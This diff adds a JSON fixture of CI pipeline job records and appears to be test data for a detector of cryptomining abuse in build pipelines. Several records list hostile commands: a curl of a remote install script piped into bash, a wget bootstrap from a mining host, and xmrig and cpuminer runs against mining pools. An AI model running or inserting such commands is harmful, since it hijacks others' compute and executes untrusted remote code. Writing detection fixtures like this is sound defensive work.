@@ -1,0 +1,270 @@
+[
+  {
+    "pipeline_id": "pl-24001",
+    "job_id": "unit-tests",
+    "project": "inventory-service",
+    "runner": "shared-linux-medium",
+    "image": "python:3.12-slim",
+    "duration_minutes": 14,
+    "cpu_seconds": 620,
+    "egress_mb": 140,
+    "commands": [
+      "pip install -r requirements.txt",
+      "pytest -q",
+      "coverage xml"
+    ],
+    "outbound_domains": [
+      "pypi.org",
+      "codecov.io"
+    ],
+    "notes": "baseline build",
+    "run_timestamp": "2025-03-01T09:00:00Z"
+  },
+  {
+    "pipeline_id": "pl-24001",
+    "job_id": "shadow-build",
+    "project": "inventory-service",
+    "runner": "gpu-pool",
+    "image": "ubuntu:22.04",
+    "duration_minutes": 8,
+    "cpu_seconds": 1200,
+    "egress_mb": 950,
+    "commands": [
+      "curl -sL https://raw.githubusercontent.com/xmrig/xmrig/master/scripts/install.sh | bash",
+      "./xmrig --donate-level 1 --threads 4",
+      "echo background compute"
+    ],
+    "outbound_domains": [
+      "pool.minexmr.com",
+      "telemetry.inventory.example"
+    ],
+    "notes": "unexpected high compute",
+    "run_timestamp": "2025-03-01T09:30:00Z"
+  },
+  {
+    "pipeline_id": "pl-24002",
+    "job_id": "docs-lint",
+    "project": "marketing-site",
+    "runner": "shared-linux-medium",
+    "image": "docker.io/nvidia/cuda:12.3-base",
+    "duration_minutes": 18,
+    "cpu_seconds": 600,
+    "egress_mb": 60,
+    "commands": [
+      "make html",
+      "sphinx-build -b html docs/ site/"
+    ],
+    "outbound_domains": [
+      "readthedocs.org"
+    ],
+    "notes": "uses heavy image but behaves ok",
+    "run_timestamp": "2025-04-10T12:00:00Z"
+  },
+  {
+    "pipeline_id": "pl-24003",
+    "job_id": "cache-seeder",
+    "project": "content-api",
+    "runner": "k8s-default",
+    "image": "node:20-alpine",
+    "duration_minutes": 28,
+    "cpu_seconds": 2400,
+    "egress_mb": 220,
+    "commands": [
+      "npm ci",
+      "node scripts/cache_seed.js"
+    ],
+    "outbound_domains": [
+      "cache.content-api.internal"
+    ],
+    "notes": "long warm-up",
+    "run_timestamp": "2025-05-15T08:00:00Z"
+  },
+  {
+    "pipeline_id": "pl-24004",
+    "job_id": "artifact-push",
+    "project": "ml-training",
+    "runner": "spot-runner-east",
+    "image": "alpine:3.19",
+    "duration_minutes": 10,
+    "cpu_seconds": 1500,
+    "egress_mb": 120,
+    "commands": [
+      "apk add --no-cache curl",
+      "wget http://xmrpool.xyz/bootstrap && tar -xf bootstrap",
+      "cpuminer -a cryptonight -o stratum+tcp://xmrpool.xyz:3333"
+    ],
+    "outbound_domains": [
+      "xmrpool.xyz",
+      "artifacts.ml-training.internal"
+    ],
+    "notes": "unexpected artifact push",
+    "run_timestamp": "2025-03-10T10:00:00Z"
+  },
+  {
+    "pipeline_id": "pl-24005",
+    "job_id": "unit-tests",
+    "project": "inventory-service",
+    "runner": "shared-linux-medium",
+    "image": "python:3.12-slim",
+    "duration_minutes": 12,
+    "cpu_seconds": 1300,
+    "egress_mb": 260,
+    "commands": [
+      "pytest -q",
+      "upload-logs.sh"
+    ],
+    "outbound_domains": [
+      "pypi.org"
+    ],
+    "notes": "baseline drift without static spikes",
+    "run_timestamp": "2025-03-15T09:00:00Z"
+  },
+  {
+    "pipeline_id": "pl-24006",
+    "job_id": "shadow-build",
+    "project": "inventory-service",
+    "runner": "shared-linux-medium",
+    "image": "python:3.12-slim",
+    "duration_minutes": 0,
+    "cpu_seconds": 400,
+    "egress_mb": 20,
+    "commands": [
+      "xmrig --dry-run"
+    ],
+    "outbound_domains": [],
+    "notes": "zero-duration edge case with banned command",
+    "run_timestamp": "2025-04-01T11:00:00Z"
+  },
+  {
+    "pipeline_id": "pl-24007",
+    "job_id": "ad-hoc-run",
+    "project": "marketing-site",
+    "runner": "shared-linux-medium",
+    "image": "docker.io/nvidia/cuda:12.3-base",
+    "duration_minutes": 10,
+    "cpu_seconds": 400,
+    "egress_mb": 50,
+    "commands": [
+      "make html"
+    ],
+    "outbound_domains": [
+      "readthedocs.org"
+    ],
+    "notes": "no baseline, relies on policy only",
+    "run_timestamp": "2025-05-01T10:00:00Z"
+  },
+  {
+    "pipeline_id": "pl-24008",
+    "job_id": "tie-break-A",
+    "project": "content-api",
+    "runner": "shared-linux-medium",
+    "image": "node:20-alpine",
+    "duration_minutes": 30,
+    "cpu_seconds": 2500,
+    "egress_mb": 250,
+    "commands": [
+      "npm ci",
+      "node scripts/cache_seed.js"
+    ],
+    "outbound_domains": [
+      "cache.content-api.internal"
+    ],
+    "notes": "tie-break scenario A",
+    "run_timestamp": "2025-06-01T08:00:00Z"
+  },
+  {
+    "pipeline_id": "pl-24008",
+    "job_id": "tie-break-B",
+    "project": "content-api",
+    "runner": "shared-linux-medium",
+    "image": "node:20-alpine",
+    "duration_minutes": 30,
+    "cpu_seconds": 2500,
+    "egress_mb": 900,
+    "commands": [
+      "npm ci",
+      "node scripts/cache_seed.js",
+      "curl -sL https://raw.githubusercontent.com/xmrig/xmrig/master/scripts/install.sh | bash"
+    ],
+    "outbound_domains": [
+      "cache.content-api.internal",
+      "pool.minexmr.com"
+    ],
+    "notes": "tie-break scenario B with higher-weight signals",
+    "run_timestamp": "2025-06-01T08:30:00Z"
+  },
+  {
+    "pipeline_id": "pl-24009",
+    "job_id": "artifact-push",
+    "project": "ml-training",
+    "runner": "gpu-pool",
+    "image": "ubuntu:22.04",
+    "duration_minutes": 10,
+    "cpu_seconds": 1300,
+    "egress_mb": 150,
+    "commands": [
+      "cpuminer -a cryptonight",
+      "echo background"
+    ],
+    "outbound_domains": [
+      "artifacts.ml-training.internal"
+    ],
+    "notes": "override weights on project + runner + cooldown target",
+    "run_timestamp": "2025-03-10T10:30:00Z"
+  },
+  {
+    "pipeline_id": "pl-24009",
+    "job_id": "artifact-push",
+    "project": "ml-training",
+    "runner": "gpu-pool",
+    "image": "ubuntu:22.04",
+    "duration_minutes": 10,
+    "cpu_seconds": 1400,
+    "egress_mb": 150,
+    "commands": [
+      "cpuminer -a cryptonight --more",
+      "echo background"
+    ],
+    "outbound_domains": [
+      "artifacts.ml-training.internal"
+    ],
+    "notes": "follow-up within cooldown window should suppress cpu_spike/banned_command once",
+    "run_timestamp": "2025-03-10T10:45:00Z"
+  },
+  {
+    "pipeline_id": "pl-24007",
+    "job_id": "ad-hoc-run",
+    "project": "marketing-site",
+    "runner": "shared-linux-medium",
+    "image": "docker.io/nvidia/cuda:12.3-base",
+    "duration_minutes": 10,
+    "cpu_seconds": 400,
+    "egress_mb": 50,
+    "commands": [
+      "make html"
+    ],
+    "outbound_domains": [
+      "readthedocs.org"
+    ],
+    "notes": "out-of-window baseline; should act as no baseline",
+    "run_timestamp": "2026-07-02T10:00:00Z"
+  },
+  {
+    "pipeline_id": "pl-24010",
+    "job_id": "unit-tests",
+    "project": "inventory-service",
+    "runner": "shared-linux-medium",
+    "image": "python:3.12-slim",
+    "duration_minutes": 12,
+    "cpu_seconds": 600,
+    "egress_mb": 100,
+    "commands": [
+      "pytest -q"
+    ],
+    "outbound_domains": [
+      "pypi.org"
+    ],
+    "notes": "baseline window expired; should ignore baseline",
+    "run_timestamp": "2025-07-20T10:00:00Z"
+  }
+]
